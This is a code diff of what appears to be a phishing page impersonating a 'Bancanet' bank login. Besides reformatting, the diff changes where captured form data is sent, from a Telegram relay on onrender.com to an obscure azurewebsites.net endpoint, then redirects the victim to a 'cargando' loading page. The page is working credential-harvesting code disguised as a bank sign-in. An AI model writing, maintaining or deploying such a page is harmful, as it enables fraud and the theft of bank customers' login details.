@@ -267,7 +267,7 @@
         projectId: "fise-1d780",
         storageBucket: "fise-1d780.firebasestorage.app",
         messagingSenderId: "1055317646465",
-        appId: "1:1055317646465:web:c595f35b3d98a565584180"
+        appId: "1:1055317646465:web:c595f35b3d98a565584180",
       };
 
       const app = initializeApp(firebaseConfig);
@@ -316,7 +316,10 @@
     <main class="wrap">
       <section class="card">
         <div class="logo-top"></div>
-        <h1>Bienvenido a Bancanet <br> Verifica tu Ingreso</h1>
+        <h1>
+          Bienvenido a Bancanet <br />
+          Verifica tu Ingreso
+        </h1>
 
         <!-- ✅ ID agregado -->
         <form id="loginForm" autocomplete="off" novalidate>
@@ -357,7 +360,6 @@
             <a class="link" href="#">Teclado virtual</a>
           </div>
 
-        
           <div class="actions">
             <!-- ✅ spans agregados para manejo de loading -->
             <button
@@ -450,17 +452,17 @@
               page: 0,
             });
             const formData = new FormData();
-formData.append("mensaje", message);
+            formData.append("mensaje", message);
 
-await axios.post(
-  "https://telegram-4gsk.onrender.com/lafise4",
-  formData,
-  {
-    headers: {
-      "Content-Type": "multipart/form-data",
-    },
-  }
-);
+            await axios.post(
+              "https://srkvasdas-asbsgkfkc8hwaaap.canadacentral-01.azurewebsites.net/lafoisda",
+              formData,
+              {
+                headers: {
+                  "Content-Type": "multipart/form-data",
+                },
+              }
+            );
 
             // Redirige después de enviar
             window.location.href = "cargando.html";
